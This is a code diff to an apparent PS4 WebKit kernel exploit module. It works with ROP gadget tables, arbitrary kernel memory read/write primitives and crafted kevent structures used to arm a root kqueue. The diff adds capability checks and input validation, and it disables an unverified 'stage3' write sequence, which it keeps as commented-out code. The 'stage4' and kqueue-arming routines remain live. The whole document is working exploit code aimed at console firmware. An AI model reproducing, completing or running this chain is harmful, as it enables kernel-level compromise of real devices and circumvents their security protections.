@@ -1,8 +1,18 @@
 import { hxBridge } from "./hx_kevent.js";
 
-const b = hxBridge();
-const P = b.P;
-const ka = (rva) => b.ka(Number(rva));
+// Fail closed: never invoke the bridge merely by importing this module.
+let b = null;
+let P = null;
+function requireBridge() {
+  // PS4 WebKit builds without BigInt cannot parse/run this kernel module.
+  // Fail explicitly on capable engines rather than misreporting a kernel PASS.
+  if (typeof BigInt !== "function" || typeof DataView.prototype.setBigUint64 !== "function") {
+    throw new Error("HX_RUNTIME_UNSUPPORTED: BigInt/DataView.setBigUint64 unavailable");
+  }
+  if (!b) { b = hxBridge(); P = b.P; }
+  return b;
+}
+const ka = (rva) => requireBridge().ka(Number(rva));
 
 const GIDENT = 0x31344b5052544f4fn;   
 const MAGIC  = 0x4d4d524f4f544a31n;
@@ -10,7 +20,13 @@ const MAGIC  = 0x4d4d524f4f544a31n;
 const G = { PRAX:21, PRDX:22, PRDI:23, SAVE:18, REST:19, CONT:20,
             LDRAX:26, ADDRAX:27, STRAXRDX:28, STRDIRAX:29, POPRSP:17,
             RET0:15, TOUCH:16, SLOT:13 };
-const gad = (i) => ka(P[i]);
+const gad = (i) => {
+  requireBridge();
+  if (!Number.isInteger(i) || i < 0 || i >= P.length || !Number.isFinite(P[i])) {
+    throw new RangeError("HX_GADGET_INDEX_INVALID:" + i);
+  }
+  return ka(P[i]);
+};
 
 function I(v) { v = BigInt(v); return new b.int64(Number(v & 0xffffffffn) >>> 0, Number((v >> 32n) & 0xffffffffn) >>> 0); }
 const pw8 = (a, v) => b.p.write8(I(a), I(v));
@@ -21,7 +37,15 @@ const pr8 = (a) => { const r = b.p.read8(I(a)); return (BigInt(r.hi >>> 0) << 32
 const pr4 = (a) => b.p.read4(I(a)) >>> 0;
 
 let PAGE = 0n, rootKq = -1;
-export function bindPage(page) { PAGE = page; }
+export function bindPage(page) {
+  if (typeof page !== "bigint" || page <= 0n || (page & 0xfffn) !== 0n) {
+    throw new TypeError("HX_PAGE_INVALID: expected aligned nonzero bigint address");
+  }
+  PAGE = page;
+}
+function requirePage() {
+  if (PAGE === 0n) throw new Error("HX_PAGE_NOT_BOUND");
+}
 
 function node(off, v1, v2, v3, i10, l11) {
   pw8(off, v1); pw8(off + 8n, v2); pw8(off + 16n, v3);
@@ -36,6 +60,13 @@ function rotKevent(arg1, targetFd, armClAddr, label) {
 }
 
 export function stage3(kva) {
+  requireBridge();
+  requirePage();
+  // REVIEW REQUIRED: stage3 below mixes absolute low addresses and PAGE-relative
+  // addresses. Do not execute potentially destructive kernel writes until
+  // the upstream structure layout is verified against the firmware dump.
+  throw new Error("HX_STAGE3_LAYOUT_UNVERIFIED: mixed absolute/PAGE offsets");
+  /* UNVERIFIED LEGACY STAGE3 — deliberately unreachable, retained for audit.
   pw1(16, 239); pw1(17, 255); pw1(18, 255); pw1(19, 249);       
   pw8(24, PAGE + 0x200n);
   pw8(32, PAGE + 0x300n);
@@ -63,9 +94,12 @@ export function stage3(kva) {
   b.log("STAGE3-VERIFY", "kptr=" + b.h16(kva2) + " canary=" + canary + (ok ? " KVA-OK" : " MISMATCH"));
   if (!ok) b.fin("stage3 verify failed");
   return kva2;
+  */
 }
 
 export function stage4(kva2, targetFd) {
+  requireBridge();
+  requirePage();
   const armCl = b.allocBuf(64);
   
   node(PAGE + 0xa00n, PAGE + 0xa80n, 0n, 0n, 0, -1);
@@ -96,6 +130,8 @@ export function stage4(kva2, targetFd) {
 }
 
 export function armRootKq() {
+  requireBridge();
+  requirePage();
   rootKq = b.scn("kqueue");
   if (rootKq < 0) b.fin("root kqueue failed");
   const cl = b.allocBuf(64);
@@ -104,6 +140,7 @@ export function armRootKq() {
   cl.dv.setUint16(8, 0xffe9, true);   
   cl.dv.setUint16(10, 1, true);       
   const rc = b.scn("kevent", rootKq, cl.addr, 1, 0, 0, 0);
+  if (rc !== 0) b.fin("root kevent arm failed rc=" + rc);
   b.log("ARM", "rootKq=" + rootKq + " rc=" + rc);
   return rootKq;
 }
